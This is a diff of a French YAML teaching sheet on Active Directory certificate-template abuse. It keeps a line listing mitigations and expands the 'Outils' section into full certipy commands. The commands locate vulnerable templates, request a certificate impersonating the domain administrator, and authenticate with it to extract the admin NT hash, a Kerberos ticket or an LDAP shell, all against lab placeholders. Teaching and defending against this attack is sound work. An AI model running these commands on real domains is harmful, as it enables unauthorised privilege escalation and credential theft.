@@ -59,5 +59,7 @@ sections:
       - "**Parade** : retirer `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`, exiger une approbation, resserrer les droits d'inscription, et appliquer `StrongCertificateBindingEnforcement`."
   - titre: Outils
     points:
-      - "`certipy find -dc-ip 10.0.0.10 -u user -p mdp -vulnerable`."
-      - "`certipy req -ca REDFISH-CA -template ModeleVulnerable -upn administrateur -dc-ip 10.0.0.10` puis `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
+
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -stdout` — repère les modèles avec `ENROLLEE_SUPPLIES_SUBJECT` et des droits d'inscription larges ; `-text -enabled -hide-admins` pour le détail."
+      - "`certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable -upn administrateur@domaine.lab -sid S-1-5-21-…-500` — `-dns dc01.domaine.lab` pour un certificat de DC."
+      - "`certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10` — PKINIT puis U2U : le hash NT de l'admin sort (`export KRB5CCNAME=administrateur.ccache` pour le ticket) ; avec un certificat de DC : `-ldap-shell`."
